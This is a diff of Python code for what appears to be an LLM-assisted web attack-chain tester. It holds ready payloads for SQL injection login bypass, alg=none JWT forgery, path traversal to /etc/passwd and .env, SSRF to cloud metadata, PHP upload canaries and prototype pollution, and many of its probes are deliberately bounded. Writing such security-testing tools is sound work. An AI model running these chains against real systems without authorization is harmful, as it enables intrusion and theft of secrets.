+                        "unauthorized", "access denied",
+                    ],
+                },
+                "note": "Single bounded $ne operator probe; response alone is not proof of authentication",
+            }],
+        ),
+        "credential_login": Hypothesis(
+            chain_type="credential_login",
+            findings_used=findings,
+            reasoning=(
+                f"Fallback: make one login attempt against the observed submission route "
+                f"{login_submission['path'] if login_submission else login_path} using a "
+                "redacted credential candidate discovered in the observed response. Values remain runtime-only."
+            ),
+            confidence=0.65,
+            source="fallback",
+            steps=[{
+                "method": "POST",
+                "path": login_submission["path"] if login_submission else login_path,
+                "headers": ({"Content-Type": "application/x-www-form-urlencoded"}
+                            if login_submission and login_submission["form"]
+                            else {"Content-Type": "application/json"}),
+                "body": {
+                    (login_submission["username_field"] if login_submission else "email"): "{{credential_username}}",
+                    (login_submission["password_field"] if login_submission else "password"): "{{credential_password}}",
+                },
+                **({"body_format": "form"} if login_submission and login_submission["form"] else {}),
+                "allow_redirects": False,
+                "extract_header": {"profile_url": "Location"},
+                "expect": {
+                    "status_in": [200, 201, 202, 204, 302, 303],
+                    "body_does_not_contain": [
+                        "invalid credentials", "incorrect password", "login failed",
+                        "unauthorized", "access denied",
+                    ],
+                },
+                "note": "One login attempt with the redacted exposed pair; no retries or credential guessing",
+            }, {
+                "method": "GET",
+                "path": "{{profile_url}}",
+                "headers": {},
+                "body": None,
+                "expect": {
+                    "status": 200,
+                    "body_differs_from_unauthenticated": True,
+                    "body_does_not_contain": [
+                        "please log in", "please sign in", "not logged in",
+                        "invalid credentials", "unauthorized", "access denied",
+                    ],
+                },
+                "note": "Compare the discovered profile URL without and with the login session; a public unchanged profile is not authentication evidence",
+            }],
+        ),
+        "sqli_auth_bypass_to_idor": Hypothesis(
+            chain_type="sqli_auth_bypass_to_idor",
+            findings_used=findings,
+            reasoning=(
+                f"Fallback: attempt SQL injection at discovered auth endpoint {login_path} "
+                f"to bypass authentication, then reuse the captured token to access "
+                f"{protected_path} via IDOR/BOLA."
+            ),
+            confidence=0.5,
+            source="fallback",
+            steps=[
+                {
+                    "method": "POST",
+                    "path": login_path,
+                    "headers": post_headers,
+                    "body": {"email": "' OR '1'='1", "password": "x", "username": "' OR '1'='1"},
+                    **({"body_format": post_format} if post_format else {"extract": {"token": "token"}}),
+                    "expect": {"status_in": [200, 201]},
+                    "note": f"Attempt SQL injection at {login_path} to capture a session token",
+                },
+                {
+                    "method": "GET",
+                    "path": protected_path,
+                    "headers": {} if cookie_session else {"Authorization": "Bearer {{token}}"},
+                    "body": None,
+                    "expect": {"status_in": [200, 201]},
+                    "note": f"Reuse captured token to access {protected_path} via IDOR",
+                },
+            ],
+        ),
+        "jwt_forgery_to_admin": Hypothesis(
+            chain_type="jwt_forgery_to_admin",
+            findings_used=findings,
+            reasoning=(
+                f"Fallback: obtain a JWT from {login_path}, forge an unsigned alg=none "
+                f"token with admin claims, then access {protected_path}."
+            ),
+            confidence=0.5,
+            source="fallback",
+            steps=[
+                {
+                    "method": "POST",
+                    "path": login_path,
+                    "headers": {"Content-Type": "application/json"},
+                    "body": {"email": "' OR '1'='1", "password": "x", "username": "' OR '1'='1"},
+                    "extract": {"token": "token"},
+                    "expect": {"status_in": [200, 201]},
+                    "note": "Obtain a baseline JWT token",
+                },
+                {
+                    "action": "forge_jwt",
+                    "strategy": "none",
+                    "source": "{{token}}",
+                    "overrides": {"data": {"role": "admin", "email": "admin@example.com"}},
+                    "bind": "forged_token",
+                    "note": "Forge unsigned JWT (alg=none) with admin role claim",
+                },
+                {
+                    "method": "GET",
+                    "path": protected_path,
+                    "headers": {"Authorization": "Bearer {{forged_token}}"},
+                    "body": None,
+                    "expect": {"status_in": [200, 201]},
+                    "note": f"Access {protected_path} with forged admin token",
+                },
+            ],
+        ),
+        "mass_assignment_to_admin": Hypothesis(
+            chain_type="mass_assignment_to_admin",
+            findings_used=findings,
+            reasoning=(
+                f"Fallback: register at {register_path} with an injected 'role': 'admin' "
+                f"field (mass assignment), then login at {login_path} and access {protected_path}."
+            ),
+            confidence=0.5,
+            source="fallback",
+            steps=[
+                {
+                    "method": "POST",
+                    "path": register_path,
+                    "headers": post_headers,
+                    "body": registration_body,
+                    **({"body_format": post_format} if post_format else {}),
+                    "expect": {"status_in": [200, 201]},
+                    "note": f"Register at {register_path} with mass-assigned admin role",
+                },
+                {
+                    "method": "POST",
+                    "path": login_path,
+                    "headers": post_headers,
+                    "body": {"email": reg_email, "password": reg_pass, "username": reg_username},
+                    **({"body_format": post_format} if post_format else ({"extract": {"token": token_path}} if token_path else {})),
+                    "expect": {"status_in": [200, 201]},
+                    "note": "Login with the newly registered mass-assigned admin account",
+                },
+                {
+                    "method": "GET",
+                    "path": protected_path,
+                    "headers": {} if cookie_session else {"Authorization": "Bearer {{token}}"},
+                    "body": None,
+                    "expect": {"status_in": [200, 201]},
+                    "note": f"Confirm admin access at {protected_path}",
+                },
+            ],
+        ),
+        "path_traversal_to_secret_leak": Hypothesis(
+            chain_type="path_traversal_to_secret_leak",
+            findings_used=findings,
+            reasoning=(
+                f"Fallback: request sensitive configuration/environment file using path traversal "
+                f"via {file_path}, extract disclosed credentials or tokens, and test against {protected_path}."
+            ),
+            confidence=0.4,
+            source="fallback",
+            steps=[
+                {
+                    "method": "GET",
+                    "path": f"{file_path}../../../../etc/passwd" if "?" in file_path else f"{file_path}/../../../../etc/passwd",
+                    "headers": {},
+                    "body": None,
+                    "expect": {"status": 200, "body_regex": r"root:.*:0:0:"},
+                    "note": "Verify arbitrary file reading via path traversal sequence",
+                },
+                {
+                    "method": "GET",
+                    "path": f"{file_path}../../../../.env" if "?" in file_path else f"{file_path}/../../../../.env",
+                    "headers": {},
+                    "body": None,
+                    "expect": {"status_in": [200, 201], "body_does_not_contain": ["404 Not Found", "Cannot GET"]},
+                    "note": "Retrieve application environment configuration and secret keys",
+                },
+            ],
+        ),
+        "ssrf_to_internal_metadata": Hypothesis(
+            chain_type="ssrf_to_internal_metadata",
+            findings_used=findings,
+            reasoning=(
+                f"Fallback: submit an internal metadata URL parameter to {ssrf_path} to query "
+                f"cloud instance metadata or internal services."
+            ),
+            confidence=0.4,
+            source="fallback",
+            steps=[
+                {
+                    "method": "GET",
+                    "path": f"{ssrf_path}http://169.254.169.254/latest/meta-data/" if "?" in ssrf_path else f"{ssrf_path}?url=http://169.254.169.254/latest/meta-data/",
+                    "headers": {},
+                    "body": None,
+                    "expect": {"status": 200},
+                    "note": "Verify SSRF reaching cloud instance metadata service",
+                },
+            ],
+        ),
+        "cors_misconfig_to_data_theft": Hypothesis(
+            chain_type="cors_misconfig_to_data_theft",
+            findings_used=findings,
+            reasoning=(
+                f"Fallback: send request with arbitrary Origin to {protected_path} "
+                f"to evaluate if Access-Control-Allow-Origin reflects origin with credentials permitted."
+            ),
+            confidence=0.5,
+            source="fallback",
+            steps=[
+                {
+                    "method": "GET",
+                    "path": protected_path,
+                    "headers": {"Origin": "https://evil-cross-origin.example.com"},
+                    "body": None,
+                    "expect": {
+                        "status_in": [200, 201, 204, 304],
+                        "header_has": {"Access-Control-Allow-Origin": "evil-cross-origin.example.com"},
+                    },
+                    "note": "Test CORS origin reflection on authenticated endpoint",
+                },
+            ],
+        ),
+        "open_redirect_to_auth_theft": Hypothesis(
+            chain_type="open_redirect_to_auth_theft",
+            findings_used=findings,
+            reasoning=(
+                f"Fallback: supply an external redirect destination to {redirect_path} to test "
+                f"whether authentication workflows allow redirecting tokens/callbacks offsite."
+            ),
+            confidence=0.4,
+            source="fallback",
+            steps=[
+                {
+                    "method": "GET",
+                    "path": f"{redirect_path}https://attacker.example.com" if "?" in redirect_path else f"{redirect_path}?url=https://attacker.example.com",
+                    "headers": {},
+                    "body": None,
+                    "allow_redirects": False,
+                    "expect": {
+                        "status_in": [301, 302, 303, 307, 308],
+                        "header_has": {"Location": "attacker.example.com"},
+                    },
+                    "note": "Verify unvalidated redirect response status and Location header",
+                },
+            ],
+        ),
+        "idor_to_account_takeover": Hypothesis(
+            chain_type="idor_to_account_takeover",
+            findings_used=findings,
+            reasoning=(
+                f"Fallback: submit a modified email or role update to user endpoint {profile_path} "
+                f"with a different user identifier to evaluate broken object-level authorization."
+            ),
+            confidence=0.4,
+            source="fallback",
+            steps=[
+                {
+                    "method": "PUT",
+                    "path": profile_path,
+                    "headers": {"Content-Type": "application/json"},
+                    "body": {"email": reg_email, "role": "admin"},
+                    "expect": {"status_in": [200, 201, 204]},
+                    "note": "Verify profile update on target object ID",
+                },
+            ],
+        ),
+
+        # ── CTF-focused chain archetypes ─────────────────────────────
+        "ssti_to_rce": Hypothesis(
+            chain_type="ssti_to_rce",
+            findings_used=findings,
+            reasoning=(
+                f"Fallback: probe {template_path} with arithmetic template expressions "
+                f"({{{{7*7}}}}, ${{7*7}}, #{{7*7}}) to detect server-side template evaluation, "
+                f"then escalate to file read (e.g. /etc/passwd) via engine-specific payloads."
+            ),
+            confidence=0.5,
+            source="fallback",
+            steps=[
+                {
+                    "method": "GET",
+                    "path": template_path,
+                    "params": {"name": "{{7*7}}"},
+                    "headers": {},
+                    "body": None,
+                    "expect": {"body_contains": "49"},
+                    "note": "Jinja2/Twig SSTI probe: arithmetic expression {{7*7}} should render as 49",
+                },
+                {
+                    "method": "GET",
+                    "path": template_path,
+                    "params": {"name": "${7*7}"},
+                    "headers": {},
+                    "body": None,
+                    "expect": {"body_contains": "49"},
+                    "note": "FreeMarker/Mako SSTI probe: ${7*7} rendered as 49 confirms evaluation",
+                },
+            ],
+        ),
+        "python_eval_to_rce": Hypothesis(
+            chain_type="python_eval_to_rce",
+            findings_used=findings,
+            reasoning=(
+                f"Fallback: submit bounded arithmetic expressions to the observed code/formula "
+                f"surface {python_eval_surface['path'] if python_eval_surface else 'unresolved'} "
+                "and treat a distinctive numeric result as evaluation evidence only. "
+                "OS-command reachability is intentionally out of scope and requires human review."
+            ),
+            confidence=0.55,
+            source="fallback",
+            steps=(
+                [{
+                    "method": "POST",
+                    "path": python_eval_surface["path"] if python_eval_surface else "/execute",
+                    "headers": {"Content-Type": "application/x-www-form-urlencoded"},
+                    "body_format": "form",
+                    "body": {python_eval_surface["field"] if python_eval_surface else "code": "2**64"},
+                    "expect": {"status": 200, "body_contains": "18446744073709551616"},
+                    "note": "Bounded arithmetic probe with a unique 20-digit result; numeric output indicates evaluation, not OS command execution",
+                }, {
+                    "method": "POST",
+                    "path": python_eval_surface["path"] if python_eval_surface else "/execute",
+                    "headers": {"Content-Type": "application/x-www-form-urlencoded"},
+                    "body_format": "form",
+                    "body": {python_eval_surface["field"] if python_eval_surface else "code": "999999*999999"},
+                    "expect": {"status": 200, "body_contains": "999998000001"},
+                    "note": "Second bounded arithmetic probe with a unique 12-digit result for repeatability",
+                }]
+            ),
+        ),
+        "php_type_juggling_to_auth_bypass": Hypothesis(
+            chain_type="php_type_juggling_to_auth_bypass",
+            findings_used=findings,
+            reasoning=(
+                f"Fallback: probe {login_path} with PHP loose-comparison payloads — "
+                f"JSON true, integer 0, and magic-hash password values — to detect "
+                f"type juggling authentication bypass."
+            ),
+            confidence=0.5,
+            source="fallback",
+            steps=[
+                {
+                    "method": "POST",
+                    "path": login_path,
+                    "headers": post_headers if form_app else {"Content-Type": "application/json"},
+                    "body": {"username": "admin", "password": True},
+                    **({"body_format": post_format} if post_format else {}),
+                    "expect": {"status_in": [200, 302], "header_does_not_contain": {"Location": ["error=1", "error=true"]}},
+                    "note": "PHP type juggling: JSON boolean true == any non-empty string in loose comparison",
+                },
+                {
+                    "method": "POST",
+                    "path": login_path,
+                    "headers": post_headers if form_app else {"Content-Type": "application/json"},
+                    "body": {"username": "admin", "password": 0},
+                    **({"body_format": post_format} if post_format else {}),
+                    "expect": {"status_in": [200, 302], "header_does_not_contain": {"Location": ["error=1", "error=true"]}},
+                    "note": "PHP type juggling: integer 0 == '0abc...' in loose comparison (== not ===)",
+                },
+                {
+                    "method": "POST",
+                    "path": login_path,
+                    "headers": post_headers if form_app else {"Content-Type": "application/json"},
+                    "body": {"username": "admin", "password": "240610708"},
+                    **({"body_format": post_format} if post_format else {}),
+                    "expect": {"status_in": [200, 302], "header_does_not_contain": {"Location": ["error=1", "error=true"]}, "body_does_not_contain": ["invalid", "denied", "wrong"]},
+                    "note": "Magic MD5 hash collision: '240610708' MD5 starts with 0e (== 0 in PHP)",
+                },
+            ],
+        ),
+        "insecure_deserialization_to_rce": Hypothesis(
+            chain_type="insecure_deserialization_to_rce",
+            findings_used=findings,
+            reasoning=(
+                f"Fallback: probe {serial_path} and common cookie headers with serialized "
+                f"object markers to detect PHP/Python/Java deserialization endpoints, "
+                f"then verify arbitrary code execution via a timing or file-read probe."
+            ),
+            confidence=0.4,
+            source="fallback",
+            steps=[
+                {
+                    "method": "POST",
+                    "path": serial_path,
+                    "headers": {"Content-Type": "application/x-www-form-urlencoded"},
+                    "body": {"data": "O:8:\"stdClass\":0:{}"},
+                    "expect": {"status_in": [200, 201, 500]},
+                    "note": "PHP serialized object probe: O:8:\"stdClass\":0:{} — 500 may indicate deserialization attempted",
+                },
+                {
+                    "method": "GET",
+                    "path": serial_path,
+                    "headers": {"Cookie": "data=gASVDgAAAAAAAACMA2RpcpSMA2NwdZSFlC4="},
+                    "body": None,
+                    "expect": {"status_in": [200, 400, 500]},
+                    "note": "Python pickle probe via cookie — abnormal 500 response may indicate deserialization",
+                },
+            ],
+        ),
+        "race_condition_to_privilege": Hypothesis(
+            chain_type="race_condition_to_privilege",
+            findings_used=findings,
+            reasoning=(
+                f"Fallback: identify the state-mutation endpoint {state_path} and confirm "
+                f"it performs a stateful operation susceptible to concurrent duplicate requests "
+                f"(TOCTOU). Single-request probe determines baseline behavior."
+            ),
+            confidence=0.4,
+            source="fallback",
+            steps=[
+                {
+                    "method": "POST",
+                    "path": state_path,
+                    "headers": {"Content-Type": "application/json"},
+                    "body": {"code": "TESTRACE", "amount": 1},
+                    "expect": {"status_in": [200, 201, 204, 400]},
+                    "note": (
+                        "Baseline probe of stateful endpoint — a 200/204 confirms the action is "
+                        "accepted. Race condition requires concurrent requests (tool flag: --race)."
+                    ),
+                },
+            ],
+        ),
+        "file_upload_to_rce": Hypothesis(
+            chain_type="file_upload_to_rce",
+            findings_used=findings,
+            reasoning=(
+                f"Fallback: submit a benign canary file to the discovered multipart upload "
+                f"form {upload_path or '/upload'} using field {upload_field or 'file'} and "
+                "try a bounded image and extension variant matrix. A chain is confirmed "
+                "only when the PHP canary marker is returned."
+            ),
+            confidence=0.2,
+            source="fallback",
+            steps=[{
+                "action": "upload_variants",
+                "path": upload_path or "/upload",
+                "field": upload_field or "file",
+                # Kept on the step for compatibility with existing report
+                # readers. The action uses the bounded variants below.
+                "files": {
+                    upload_field or "file": {
+                        "filename": "canary.jpg",
+                        "content_base64": "/9j/4AAQSkZJRgABAQAAAQABAAD/",
+                        "content_type": "image/jpeg",
+                    },
+                },
+                "variants": [
+                    {
+                        "filename": "canary.jpg",
+                        "content_base64": "/9j/4AAQSkZJRgABAQAAAQABAAD/",
+                        "content_type": "image/jpeg",
+                    },
+                    {
+                        "filename": "canary.php",
+                        "content": "<?php echo 'WEB_CHAIN_PHP_CANARY'; ?>",
+                        "content_type": "image/jpeg",
+                        "marker": "WEB_CHAIN_PHP_CANARY",
+                    },
+                    {
+                        "filename": "canary.php.jpg",
+                        "content": "<?php echo 'WEB_CHAIN_PHP_CANARY'; ?>",
+                        "content_type": "image/jpeg",
+                        "marker": "WEB_CHAIN_PHP_CANARY",
+                    },
+                    {
+                        "filename": "canary.jpg.php",
+                        "content": "<?php echo 'WEB_CHAIN_PHP_CANARY'; ?>",
+                        "content_type": "image/jpeg",
+                        "marker": "WEB_CHAIN_PHP_CANARY",
+                    },
+                    {
+                        "filename": "canary.phtml",
+                        "content": "<?php echo 'WEB_CHAIN_PHP_CANARY'; ?>",
+                        "content_type": "image/jpeg",
+                        "marker": "WEB_CHAIN_PHP_CANARY",
+                    },
+                    {
+                        "filename": "canary.php",
+                        "content": "GIF89a<?php echo 'WEB_CHAIN_PHP_CANARY'; ?>",
+                        "content_type": "image/jpeg",
+                        "marker": "WEB_CHAIN_PHP_CANARY",
+                    },
+                    {
+                        "filename": "canary.jpg",
+                        "content": "<?php echo 'WEB_CHAIN_PHP_CANARY'; ?>",
+                        "content_type": "image/jpeg",
+                        "marker": "WEB_CHAIN_PHP_CANARY",
+                    },
+                    {
+                        "filename": "canary.PHP",
+                        "content": "<?php echo 'WEB_CHAIN_PHP_CANARY'; ?>",
+                        "content_type": "image/jpeg",
+                        "marker": "WEB_CHAIN_PHP_CANARY",
+                    },
+                    {
+                        "filename": "canary.Php",
+                        "content": "<?php echo 'WEB_CHAIN_PHP_CANARY'; ?>",
+                        "content_type": "image/jpeg",
+                        "marker": "WEB_CHAIN_PHP_CANARY",
+                    },
+                    {
+                        "filename": "canary.pHp",
+                        "content": "<?php echo 'WEB_CHAIN_PHP_CANARY'; ?>",
+                        "content_type": "image/jpeg",
+                        "marker": "WEB_CHAIN_PHP_CANARY",
+                    },
+                    {
+                        "filename": "canary.php5",
+                        "content": "<?php echo 'WEB_CHAIN_PHP_CANARY'; ?>",
+                        "content_type": "image/jpeg",
+                        "marker": "WEB_CHAIN_PHP_CANARY",
+                    },
+                    {
+                        "filename": "canary.php7",
+                        "content": "<?php echo 'WEB_CHAIN_PHP_CANARY'; ?>",
+                        "content_type": "image/jpeg",
+                        "marker": "WEB_CHAIN_PHP_CANARY",
+                    },
+                    {
+                        "filename": "canary.pht",
+                        "content": "<?php echo 'WEB_CHAIN_PHP_CANARY'; ?>",
+                        "content_type": "image/jpeg",
+                        "marker": "WEB_CHAIN_PHP_CANARY",
+                    },
+                    {
+                        "filename": "canary.phar",
+                        "content": "<?php echo 'WEB_CHAIN_PHP_CANARY'; ?>",
+                        "content_type": "image/jpeg",
+                        "marker": "WEB_CHAIN_PHP_CANARY",
+                    },
+                    {
+                        "filename": "canary.inc",
+                        "content": "<?php echo 'WEB_CHAIN_PHP_CANARY'; ?>",
+                        "content_type": "image/jpeg",
+                        "marker": "WEB_CHAIN_PHP_CANARY",
+                    },
+                ],
+                "note": "Try bounded upload variants and confirm only when the canary marker is returned.",
+            }],
+        ),
+        "graphql_introspection_to_bola": Hypothesis(
+            chain_type="graphql_introspection_to_bola",
+            findings_used=findings,
+            reasoning=(
+                f"Fallback: query the GraphQL introspection schema at {graphql_path} to enumerate "
+                f"all types and fields, then probe user/object queries with arbitrary IDs to test "
+                f"for broken object-level authorization."
+            ),
+            confidence=0.5,
+            source="fallback",
+            steps=[
+                {
+                    "method": "POST",
+                    "path": graphql_path,
+                    "headers": {"Content-Type": "application/json"},
+                    "body": {"query": "{__schema{types{name fields{name}}}}"},
+                    "expect": {
+                        "status_in": [200],
+                        "body_contains": "__schema",
+                    },
+                    "note": "GraphQL introspection: confirm schema is exposed (not disabled)",
+                },
+                {
+                    "method": "POST",
+                    "path": graphql_path,
+                    "headers": {"Content-Type": "application/json"},
+                    "body": {"query": "{user(id: 1){id email role}}"},
+                    "expect": {
+                        "status_in": [200],
+                        "body_does_not_contain": ["Unauthorized", "Forbidden", "not allowed"],
+                    },
+                    "note": "GraphQL BOLA: access user(id:1) object without ownership — missing authz = confirmed",
+                },
+            ],
+        ),
+        "prototype_pollution_to_privilege": Hypothesis(
+            chain_type="prototype_pollution_to_privilege",
+            findings_used=findings,
+            reasoning=(
+                f"Fallback: inject __proto__ or constructor.prototype into {json_merge_path} "
+                f"JSON body and {login_path} query parameters to test whether server-side "
+                f"prototype pollution propagates to access control checks."
+            ),
+            confidence=0.4,
+            source="fallback",
+            steps=[
+                {
+                    "method": "POST",
+                    "path": json_merge_path,
+                    "headers": {"Content-Type": "application/json"},
+                    "body": {"__proto__": {"admin": True, "role": "admin"}},
+                    "expect": {"status_in": [200, 201, 204]},
+                    "note": "Prototype pollution via JSON body: inject __proto__.admin=true",
+                },
+                {
+                    "method": "POST",
+                    "path": json_merge_path,
+                    "headers": {"Content-Type": "application/json"},
+                    "body": {"constructor": {"prototype": {"admin": True}}},
+                    "expect": {"status_in": [200, 201, 204]},
+                    "note": "Prototype pollution via constructor.prototype path",
+                },
+                {
+                    "method": "GET",
+                    "path": protected_path,
+                    "headers": {},
+                    "body": None,
+                    "expect": {
+                        "status_in": [200, 201],
+                        "body_does_not_contain": ["Unauthorized", "Forbidden", "403"],
+                    },
+                    "note": "Verify privileged endpoint is now reachable after prototype pollution",
+                },
+            ],
+        ),
+    }
+
+    template_probe = hypotheses["ssti_to_rce"]
+    template_probe.steps = [{
+        "action": "any_of",
+        "alternatives": template_probe.steps,
+        "note": "Try template syntaxes independently; a match is a template-evaluation observation",
+    }]
+    template_probe.reasoning = "Probe alternative template syntaxes. A match does not establish command execution."
+    hypotheses["insecure_deserialization_to_rce"].reasoning = (
+        "Collect deserialization probe responses. Parser errors do not establish command execution."
+    )
+    hypotheses["race_condition_to_privilege"].steps[0]["note"] = (
+        "Collect a sequential baseline response. Concurrent execution and state-change verification are pending."
+    )
+    if repeat_field not in profile_spec.get("registration_fields", ()):
+        hypotheses["mass_assignment_to_admin"].steps[0]["body"].pop(
+            profile_spec["registration_repeat_field"], None
+        )
+    return hypotheses
+
+
+def _unique_email(domain: str = "example.com") -> str:
+    """Generate a unique email per run so repeated tests avoid duplicate user conflicts."""
+    return f"mass_admin_{_unique_id()}@{domain}"
+
+
+def _bind_bounded_upload_payload(steps: list[dict], fallback_steps: list[dict]) -> list[dict]:
+    """Keep upload-family payloads in the curated workflow.
+
+    The model may identify the upload route and assertions, but a raw
+    multipart body from the model cannot provide a reliable boundary or a
+    bounded file payload. Reuse the family payload for upload POST steps.
+    """
+    payload_step = next(
+        (step for step in fallback_steps if isinstance(step.get("files"), dict)),
+        None,
+    )
+    if not payload_step:
+        return steps
+
+    payload = payload_step["files"]
+    upload_path = str(payload_step.get("path", ""))
+    bound = []
+    seen_upload_steps = set()
+    for step in steps:
+        current = dict(step)
+        method = str(current.get("method", "GET")).upper()
+        headers = dict(current.get("headers") or {})
+        content_type = next(
+            (str(value).lower() for key, value in headers.items()
+             if str(key).lower() == "content-type"),
+            "",
+        )
+        is_upload = (
+            method == "POST"
+            and ("multipart/form-data" in content_type
+                 or str(current.get("path", "")) == upload_path
+                 or "upload" in str(current.get("path", "")).lower())
+        )
+        if is_upload:
+            current.pop("body", None)
+            current["files"] = payload
+            current["headers"] = {
+                key: value for key, value in headers.items()
+                if str(key).lower() != "content-type"
+            }
+            signature = (
+                method,
+                str(current.get("path", "")),
+                repr(current.get("files")),
+            )
+            if signature in seen_upload_steps:
+                continue
+            seen_upload_steps.add(signature)
+        bound.append(current)
+    return bound
+
+
+def _sanitize_steps(steps: list[dict], findings: list[dict] | None = None,
+                    profile: str = "generic") -> list[dict]:
+    """Sanitizes LLM-generated steps: normalizes methods, fixes common endpoint aliases,
+    ensures required registration fields, and links registered credentials to subsequent login steps."""
+    sanitized = []
+    registered_email = None
+    registered_password = None
+
+    discovered_paths = set()
+    if findings:
+        for f in findings:
+            val = str(f.get("value") or "")
+            cleaned = _clean_path(val)
+            if cleaned:
+                discovered_paths.add(cleaned)
+
+    for step in steps:
+        s = dict(step)
+        if "method" in s:
+            s["method"] = s["method"].upper()
+        if s.get("body") is None:
+            s["body"] = None
+
+        profile_spec = get_profile(profile)
+        route_aliases = profile_spec.get("route_aliases", {})
+        if route_aliases and "path" in s:
+            raw_path = s["path"]
+            if not discovered_paths:
+                s["path"] = route_aliases.get(raw_path, raw_path)
+            elif raw_path not in discovered_paths:
+                candidate = route_aliases.get(raw_path)
+                if candidate in discovered_paths:
+                    s["path"] = candidate
+
+        # Check for registration-like steps to ensure valid structure
+        path_lower = s.get("path", "").lower()
+        if any(reg in path_lower for reg in ("/register", "/users", "/signup")) and s.get("method") == "POST":
+            body = s.get("body") or {}
+            if isinstance(body, dict):
+                if "email" not in body or not body.get("email"):
+                    body["email"] = _unique_email(
+                        get_profile(profile)["registration_domain"]
+                    )
+                elif isinstance(body["email"], str) and not body["email"].startswith("{{"):
+                    if not body["email"]:
+                        body["email"] = _unique_email(
+                            get_profile(profile)["registration_domain"]
+                        )
+
+                if "password" not in body or not body.get("password"):
+                    body["password"] = "Password123!"
+                registration_fields = set(profile_spec.get("registration_fields", ()))
+                repeat_field = profile_spec.get("registration_repeat_field")
+                if repeat_field in registration_fields and repeat_field not in body:
+                    body[repeat_field] = body["password"]
+                for field in profile_spec.get("privilege_fields", ()):
+                    if field in registration_fields and field not in body:
+                        body[field] = True if field == "isAdmin" else "admin"
+                s["body"] = body
+
+                registered_email = body["email"]
+                registered_password = body["password"]
+
+        # If a login step follows a registration step, synchronize credentials
+        if any(auth in path_lower for auth in ("/login", "/auth", "/signin")) and s.get("method") == "POST":
+            body = s.get("body") or {}
+            if isinstance(body, dict) and registered_email and registered_password:
+                body["email"] = registered_email
+                body["password"] = registered_password
+                s["body"] = body
+
+            # Correct common token extraction paths
+            expect = s.get("expect") or {}
+            if isinstance(expect, dict):
+                jh = expect.get("json_has", "")
+                token_paths = profile_spec.get("token_paths", ("token",))
+                if jh == "token" and token_paths and s.get("path") in profile_spec.get("route_aliases", {}).values():
+                    expect["json_has"] = token_paths[0]
+                s["expect"] = expect
+
+            extract = s.get("extract") or {}
+            if isinstance(extract, dict):
+                for name, path in list(extract.items()):
+                    if "token" in name.lower() and path == "token" and token_paths and s.get("path") in profile_spec.get("route_aliases", {}).values():
+                        extract[name] = token_paths[0]
+                s["extract"] = extract
+
+        sanitized.append(s)
+    return sanitized
+
+
+def _ensure_login_steps_have_email(steps: list[dict], profile: str = "generic") -> list[dict]:
+    """If the LLM provided an empty body for a login step without prior registration,
+    populate it with standard authentication-bypass payload so the request is testable."""
+    out = []
+    has_registration = any(
+        any(reg in s.get("path", "").lower() for reg in ("/register", "/users", "/signup"))
+        and s.get("method", "").upper() == "POST"
+        for s in steps
+    )
+    for s in steps:
+        step = dict(s)
+        path_lower = step.get("path", "").lower()
+        if any(auth in path_lower for auth in ("/login", "/auth", "/signin")) and step.get("method", "").upper() == "POST":
+            body = step.get("body") or {}
+            profile_spec = get_profile(profile)
+            if isinstance(body, dict) and not has_registration and profile_spec.get("auth_bypass_payload"):
+                payload = profile_spec["auth_bypass_payload"]
+                body.update({key: value for key, value in payload.items() if key not in body or not body[key]})
+                if "email" not in body or not body.get("email"):
+                    body["email"] = "' OR 1=1--"
+                if "password" not in body or not body.get("password"):
+                    body["password"] = "x"
+                step["body"] = body
+        out.append(step)
+    return out
+
+def _parse_confidence(parsed: dict) -> float:
+    """Extract a confidence score from the LLM's JSON response.
+    Accepts 'confidence' as a float 0.0–1.0 or as a percentage 0–100.
+    Falls back to a heuristic based on the 'plausible' boolean.
+
+    Malformed values such as NaN, inf, or non-finite numbers must be rejected so
+    they do not poison the chain-selection threshold logic.
+    """
+    raw = parsed.get("confidence")
+    if raw is not None:
+        try:
+            val = float(raw)
+            if not math.isfinite(val):
+                raise ValueError("non-finite confidence score")
+            # If formatted as a percentage (e.g. 20..100)
+            if 2.0 <= val <= 100.0:
+                val = val / 100.0
+            return max(0.0, min(1.0, val))
+        except (TypeError, ValueError):
+            pass
+    # Heuristic fallback: plausible=true -> 0.7, false -> 0.2
+    if parsed.get("plausible"):
+        return 0.7
+    return 0.2
+
+
+def generate_hypotheses(findings: list[dict], threshold: float | None = None,
+                        target_chains: list[str] | None = None,
+                        profile: str = "generic",
+                        use_llm: bool = True) -> list[Hypothesis]:
+    """Takes normalized findings, returns candidate (unvalidated) Hypotheses.
+
+    All findings are offered to every chain pattern, because a real chain spans
+    multiple finding categories (an injectable endpoint + an object endpoint,
+    a key exposure + an admin endpoint, etc.).
+
+    Args:
+        findings:      Normalised finding dicts from normalizer.normalize().
+        threshold:     LLM confidence threshold override (0.0–1.0).
+        target_chains: If provided, only generate hypotheses for these chain types.
+                       Used by action masking to skip post-auth chains in Pass 1
+                       and target only post-auth chains in Pass 2.
+
+    Strategy (v2 — confidence-based):
+    - The LLM is queried for a confidence score (0.0–1.0) and concrete steps.
+    - If confidence ≥ threshold: LLM steps are the *primary* attempt; curated
+      fallback steps are kept as a safety net in case LLM steps fail validation.
+    - If confidence < threshold: curated fallback steps are primary; LLM steps
+      are kept as an alternative in case fallback steps fail.
+    - The validator (validate_all) tries both, preferring the primary, and
+      promotes whichever set succeeds.
+    """
+    import time
+
+    fallback_by_type = _get_fallback_hypotheses(findings, profile=profile)
+    hypotheses: list[Hypothesis] = []
+    if not findings:
+        return hypotheses
+
+    active_threshold = threshold if threshold is not None else LLM_CONFIDENCE_THRESHOLD
+    active_chains = target_chains if target_chains is not None else CHAIN_TYPES
+    active_chains, excluded = filter_stack_incompatible_chains(findings, active_chains)
+    for chain in excluded:
+        print(f"[react_loop] skipping {chain}: incompatible with observed stack metadata")
+
+    if not use_llm:
+        return [fallback_by_type[chain] for chain in active_chains
+                if chain in fallback_by_type
+                and _fallback_is_route_bound(fallback_by_type[chain], findings)
+                and _chain_is_supported(chain, findings, profile)]
+
+    for chain_type in active_chains:
+        if not _chain_is_supported(chain_type, findings, profile):
+            print(f"[react_loop] skipping {chain_type}: no supporting recon signal")
+            continue
+        if chain_type in {"nosql_injection_login", "credential_login", "python_eval_to_rce"}:
+            bounded = fallback_by_type.get(chain_type)
+            if bounded and _fallback_is_route_bound(bounded, findings):
+                hypotheses.append(bounded)
+                print(f"[react_loop] {chain_type}: using bounded evidence-bound template")
+            else:
+                print(f"[react_loop] {chain_type}: no observed route binds the bounded template")
+            continue
+        if not _family_has_llm_signal(chain_type, findings):
+            print(f"[react_loop] skipping {chain_type}: no supporting finding class or marker")
+            continue
+        prompt = _build_prompt(chain_type, findings)
+        llm_steps = None
+        llm_reasoning = None
+        llm_confidence = 0.0
+
+        try:
